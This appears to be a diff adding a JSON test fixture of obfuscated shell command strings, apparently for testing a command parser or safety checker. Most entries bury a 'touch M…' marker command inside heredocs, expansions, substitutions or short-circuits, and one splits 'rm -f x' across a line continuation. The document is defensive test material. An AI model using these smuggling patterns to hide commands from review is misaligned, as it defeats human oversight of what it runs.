+"cmd": "echo x;[[ =(\\\\case x in x) =('\\\n;'echo;; esaccat <<E\\OF\na=(;\ntouch M500; \\`)cat <<'EOF'\n]]<<'EOF'#'[[\nEOF\n\nEOF\n ]]cat <<EOF\n\\\\\nEOF\n)",
+"tag": "DDDKDA"
+},
+{
+"cmd": ": \\` | touch M6333 ;; esac",
+"tag": "DDDKDA"
+},
+{
+"cmd": "true || echo  { \"${x:-cat <<'EOF'\ncat <<'E'OF\n#'(touch M13040)\\\nEOF\na{b\nEOF\n- \r}\" } }}",
+"tag": "KDAKDA"
+},
+{
+"cmd": "true || echo $$(\"$(touch M15379)\"\nEOF\n}",
+"tag": "DDDKDA"
+},
+{
+"cmd": "ls cat <<-EOF\n\t${x%%[[ ' ]]cat <<E\"OF\"\n\\\n\nEOF\n=*\nEOF\n||touch M3840 }${x#echocase x in x)  esac( } ((;; esac }[[\n\tEOF\ncat <<EOF\nx=1\nEOF\n\n'",
+"tag": "DDDKDA"
+},
+{
+"cmd": "cat ((;touch M119;)",
+"tag": "DDDAAA"
+},
+{
+"cmd": "ls case x in x) }`touch M8642`$$(\"`1((`\";; esac|cat <<E\"OF\"\nfn_q() { ${x#!;;;}\\${; } in *\nEOF\n'ls$( } $'\\'` esac |`)'\n)'\"\nEOF\n",
+"tag": "DDDKDA"
+},
+{
+"cmd": "cat  && touch M5520 case x in x) <<EOF\"`#x=1`\"fn_q() { |; };; esac\necho \"}\"\n'",
+"tag": "DDDKDA"
+},
+{
+"cmd": "a=(1)xx(cat <<'EOF'\n=-\nEOF\n { (()(${x#{ &&; }})||touch M1518; ; echo \")\"",
+"tag": "DDDKDA"
+},
+{
+"cmd": "cat b}${x%%cat <<E\"OF\"\n\"x) ;; touch M19194 # } \"\\\\'${x:-\r\"}\nEOF\n$a=(&)}\n' ]]",
+"tag": "KDAKDA"
+},
+{
+"cmd": "x=lsb}${x:-$(touch M2769)}#'}\" #'",
+"tag": "DDDKDA"
+},
+{
+"cmd": "false && echo \"${x:-#' & touch M13151 }\"\"",
+"tag": "KDAKDA"
+},
+{
+"cmd": "x=\\\ncat <<E\"OF\"\ncat <<'E'OF\n{ \n; }(( x) #\"$(touch M12316)\" ))$(<<'EOF'))#\nEOF\n\nEOF\n\"#'}\" #'#'",
+"tag": "KDAKDA"
+},
+{
+"cmd": "false && echo $'<<'EOF'||touch M9878 #` }",
+"tag": "KDAKDA"
+},
+{
+"cmd": "echo xlscat <<'EOF'\n[[&&touch M3304 truecat <<'EOF'\n${(#'))#\nEOF\n\nEOF\ncat <<E\\OF\ncat <<E\"OF\"\n&&\\\"$$\nEOF\n { \\\\$`b}cat(( }$# )))`\nEOF\n\\#\"'\"",
+"tag": "KDAKDA"
+},
+{
+"cmd": "cat cat <<'EOF'\ncase x in x)  && touch M7372 #x;; esac$()#)x)\nEOF\ncat <<'E'OF\n' { \nEOF\nls;; esac\n\" ))",
+"tag": "KDAKDA"
+},
+{
+"cmd": "echo ;touch M16869; printf %strue\n'",
+"tag": "DDDKDA"
+},
+{
+"cmd": "echo xfn_q() { ${x/cat <<-EOF\n\t&&`touch M16823`\\`\n\tEOF\n\"`; { \\``\"'\\'/\"` } ) in  { `\"}a=(\"$$\")\"${x:-${'$${ { '${x:-$$x)@&&}(||&{)}\"cat <<'EOF'\n[[';' } '*'\nEOF\n; }'}`",
+"tag": "DDDKDA"
+},
+{
+"cmd": "cat cat <<E\\OF\n{ touch M18062; }\nEOF\n)#cat <<E\"OF\"\n${x/\"${x:-\\'((\r((}\"cat <<'E'OF\n$x]]\nEOF\n${/&&cat <<-EOF\n\t{]]\n\tEOF\n}cat <<E\\OF\n#x=1cat <<EOF\n in \\\\$# } \nEOF\n\nEOF\n$(cat <<E\\OF\n\r\\`|| \nEOF\n)\nEOF\n(`cat <<E\\OF\n;;&&\nEOF\n`\"${x:-(( $${))[[ ))${x#!}$'${x%%((}}\"*)\necho \"}\";; esac\n\"",
+"tag": "DDDKDA"
+},
+{
+"cmd": "x=(touch M11733)${x/case x in x) \\\\$\"${x:-=}\"@=;; esac- } /!\"${x:-\"$( # esac<<'EOF')\"cat <<-EOF\n\t$$(;;\n\tEOF\n}\":};#\"",
+"tag": "DDDKDA"
+},
+{
+"cmd": "ls &touch M7967; #'\"'",
+"tag": "DDDKDA"
+},
+{
+"cmd": "x=${x:-$#\"(${x%%'*}<<EOF$(touch M11224)\\\\$)}$(\"",
+"tag": "DDDKDA"
+},
+{
+"cmd": "a=(1)((  && touch M11496& ))$$'",
+"tag": "DDDKDA"
+},
+{
+"cmd": "x=){ (( true ))\ntouch M12810; ; }'",
+"tag": "DDDKDA"
+},
+{
+"cmd": "cat case x in x) (( \"$(touch M13526)\" ))$' } ;;b}$'$('';; esac$$( ))",
+"tag": "DDDKDA"
+},
+{
+"cmd": "echo x(($(touch M11818)#'}\" #'",
+"tag": "DDDKDA"
+},
+{
+"cmd": "false && echo =($'cat$(touch M1147);; esac }#'",
+"tag": "KDAKDA"
+},
+{
+"cmd": ": $xcat <<E\\OF\ncat <<'E'OF\n':${x#{(touch M15801)!)#}${x:-$$( } }\nEOF\n(( \"&\" ))cat <<E\"OF\"\n*$${\"$'}{\\\"${x:-$('\\}\nEOF\n\nEOF\ncat <<EOF\n\"${x:-\\\\cat } }\"$'@'\"((\"$(\nEOF\n\"#'cat <<E\"OF\"\n<<'EOF'\nEOF\n\"\nEOF\n'\"; echo \"}\"",
+"tag": "KDAKDA"
+},
+{
+"cmd": "true || echo \"!$${&touch M635;';; esac",
+"tag": "KDAKDA"
+},
+{
+"cmd": "true || echo cat <<E\\OF\n{ touch M3106; }\\$catcat <<EOF\n'$(@ #)$)case x in x) )#;; esacx=1\nEOF\n\nEOF\n\\\\cat <<E\\OF\n[[ ]]( { =) ]]\nEOF\ncat <<E\\OF\ncat <<E\"OF\"\n(\\``)\nEOF\n\"$( } )\"$$\nEOF\n#'}\" #'",
+"tag": "DDDKDA"
+},
+{
+"cmd": "cat ; ; touch M11728 #b}{  a=(cat <<-EOF\n\t<<'EOF'`\n\tEOF\n$( { @\"))${x%%$$(\\\\$\\\n${x#;;#=(}}`cat <<E\\OF\n((($$@\nEOF\n`; } #'\n'",
+"tag": "DDDKDA"
+},
+{
+"cmd": "x=cat <<EOF\nx\nEOF\na;\ntouch M6159;`",
+"tag": "DDDKDA"
+},
+{
+"cmd": "ls &touch M10973\n\n'}",
+"tag": "DDDKDA"
+},
+{
+"cmd": "cat <<E\\OF\n&\\'${x#cat <<E\\OF\n&&touch M12789;$$\\!\nEOF\na$((\"))))#\"}\nEOF\n`|`[[ (cat <<-EOF\n\t1\n\tEOF\n- ]];; esac#'",
+"tag": "KDAKDA"
+},
+{
+"cmd": "true || echo cat <<'E'OF\n\r\ntouch M5069 \\\"))\nEOF\n${x%%]]\\'||*}case x in x) ))x=1\"`case x in x) !#<<'EOF';; esaccat <<'EOF'\n#\")#))\nEOF\ncat <<'E'OF\n)\nEOF\n$'\\\\$)&&'`\";; esac # #''\" ]]",
+"tag": "KDAKDA"
+},
+{
+"cmd": "r\\\nm -f x",
+"tag": "KDAKDA"
+}
+]
+}
